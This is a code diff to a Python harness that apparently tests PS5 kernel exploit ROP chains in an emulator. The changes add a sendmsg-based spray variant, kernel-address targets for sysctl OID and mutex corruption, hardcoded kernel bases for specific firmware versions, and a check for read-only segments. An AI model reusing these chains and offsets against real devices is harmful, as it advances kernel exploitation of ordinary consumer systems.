@@ -14,8 +14,9 @@ def main():
                     help='Inject error: <syscall>:<n> (e.g. read:2 fails 2nd read)')
     ap.add_argument('--clobber-r8', action='store_true',
                     help='Poison R8/R9 after syscalls (PS5 2.xx kernel behavior)')
-    ap.add_argument('--cancel-test', action='store_true',
-                    help='Replace stage_done with a cancel+sysctlbyname chain')
+    ap.add_argument('--cancel-test', nargs='?', const='aio', default=None,
+                    choices=['aio', 'sendmsg'],
+                    help='Replace stage_done with a cancel+sysctlbyname chain (aio or sendmsg)')
     args = ap.parse_args()
 
     fw = args.firmware
@@ -41,7 +42,7 @@ def main():
                 break
         if not emu:
             print('emu_scenet binary not found. Build with:')
-            print('  gcc -o emu_scenet tools/emu_scenet.c -Wall -O0 -g -Wno-format')
+            print('  cd tools/emu && make')
             return 1
 
     fw_dir = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))),
@@ -108,6 +109,46 @@ def main():
             cmd.append(f'oid_a_deadSink=0x{oid_a["deadSink"]:x}')
             if 'arg1Value' in oid_a:
                 cmd.append(f'oid_a_arg1Value=0x{oid_a["arg1Value"]:x}')
+            if 'oid_writable_kind' in ro:
+                cmd.append(f'writable_kind=0x{ro["oid_writable_kind"]:x}')
+            if 'node_mutex' in ro:
+                cmd.append(f'node_mutex=0x{ro["node_mutex"]:x}')
+            # Validate node_mutex points to writable kernel memory
+            if 'node_mutex' in ro:
+                nm_rva = ro['node_mutex']
+                kelf = os.path.join(fw_dir, 'x86_kernel.elf')
+                if os.path.exists(kelf):
+                    import struct as _st
+                    with open(kelf, 'rb') as _kf:
+                        _kd = _kf.read(1024)
+                        _phoff = _st.unpack_from('<Q', _kd, 32)[0]
+                        _phsz = _st.unpack_from('<H', _kd, 54)[0]
+                        _phnum = _st.unpack_from('<H', _kd, 56)[0]
+                        _kf.seek(0); _kd = _kf.read()
+                    _kbase = None
+                    for _i in range(_phnum):
+                        _o = _phoff + _i * _phsz
+                        if _st.unpack_from('<I', _kd, _o)[0] != 1: continue
+                        _pv = _st.unpack_from('<Q', _kd, _o+16)[0]
+                        _pms = _st.unpack_from('<Q', _kd, _o+40)[0]
+                        _pf = _st.unpack_from('<I', _kd, _o+4)[0]
+                        if _kbase is None: _kbase = _pv
+                        if _pv <= _kbase + nm_rva < _pv + _pms:
+                            if not (_pf & 2):
+                                print(f'  *** WARNING: node_mutex 0x{nm_rva:x} is in '
+                                      f'READ-ONLY segment! Will crash on real PS5. ***')
+                            break
+            # kernel binary determines flag behavior natively
+            # For raw kernel dumps, pass the kernel base VA
+            kelf = os.path.join(fw_dir, 'x86_kernel.elf')
+            kbin = os.path.join(fw_dir, 'x86_kernel.bin')
+            if not os.path.exists(kelf) and os.path.exists(kbin):
+                # Raw dump — need to know the base. Read from KERNEL offsets
+                # or use the standard non-KASLR base. For live dumps (13.20),
+                # the base is firmware-specific.
+                raw_bases = {'13.20': 0xffffffff8dcb0000, '13.60': 0xffffffff9e3f0000}
+                if fw in raw_bases:
+                    cmd.append(f'kernel_base=0x{raw_bases[fw]:x}')
     except ImportError:
         pass
 
@@ -188,15 +229,19 @@ def main():
                         self.kbase = kernel_base; self.ro = RELAPSE_OFFSETS[fw]
                         self.tune = {'waiters':10,'requests':13,'churn_before':32,
                                      'churn_after':256,'sprays':64,'worker_blockers':24,
-                                     'wait_timeout_us':10000}
+                                     'wait_timeout_us':10000,'spray_mode':'aio'}
                         self.BUF = BUF; self.CONN_FD_LOC = CONN_FD_LOC
                         self.SCRATCH = BUF + 0x2000; self.RELOAD_SIZE = 0xC000
                         self.CHAIN_A = N + buf_off + 0x7E90
                         self.CHAIN_B = CHAIN_B
                         self._next_dest = 'B'; self.fw = fw
-                        self.diag = False
+                        self.diag = False; self.spray_fd = None
                     def _cur_dest(self):
                         return self.CHAIN_B if self._next_dest == 'B' else self.CHAIN_A
+                    def _other_dest(self):
+                        return self.CHAIN_A if self._next_dest == 'B' else self.CHAIN_B
+                    def _reload_dest(self):
+                        return self._other_dest()
                     def _new_rop(self, base_off=0x50):
                         dest = self._cur_dest()
                         return _rop.Rop(self.N, self.LC, self.LK, dest + base_off,
@@ -204,14 +249,29 @@ def main():
                 o = _Orch()
                 if args.cancel_test:
                     import struct as _st
-                    # Build a chain that exercises aio_cancel + sysctlbyname
-                    # to verify chain construction without real hardware
                     o.diag = True
                     gids = _st.pack('<I', 0xAAAA0000)
-                    test_chain = o.stage_cancel_and_test(
-                        gids, 0, 'kern.smp.cpus', 0x41414141)
+                    if args.cancel_test == 'sendmsg':
+                        o.tune['spray_mode'] = 'sendmsg'
+                        o.spray_fd = 42
+                        target_kaddr = kernel_base + RELAPSE_OFFSETS[fw]['oid_a']['kindByte3']
+                        mutex_kaddr = kernel_base + RELAPSE_OFFSETS[fw]['node_mutex']
+                        setup_chain = o.stage_setup_spray_socket()
+                        setup_wrapped = wrap(setup_chain, CHAIN_B)
+                        if len(setup_wrapped) <= 0xC000:
+                            setup_wrapped = setup_wrapped.ljust(0xC000, b'\x00')
+                        with open(os.path.join(fw_dir, 'spray_setup.bin'), 'wb') as f:
+                            f.write(setup_wrapped)
+                        test_chain = o.stage_cancel_spray_and_test(
+                            gids, 0, o.spray_fd,
+                            target_kaddr, mutex_kaddr,
+                            'kern.smp.cpus', 13, 0x41414141)
+                        print(f'  sendmsg cancel_test chain: {len(test_chain)}B')
+                    else:
+                        test_chain = o.stage_cancel_and_test(
+                            gids, 0, 'kern.smp.cpus', 0x41414141)
+                        print(f'  aio cancel_test chain: {len(test_chain)}B')
                     done_wrapped = wrap(test_chain, CHAIN_B)
-                    print(f'  cancel_test chain: {len(test_chain)}B')
                 else:
                     done_chain = o.stage_done('EMU DONE')
                     done_wrapped = wrap(done_chain, CHAIN_B)
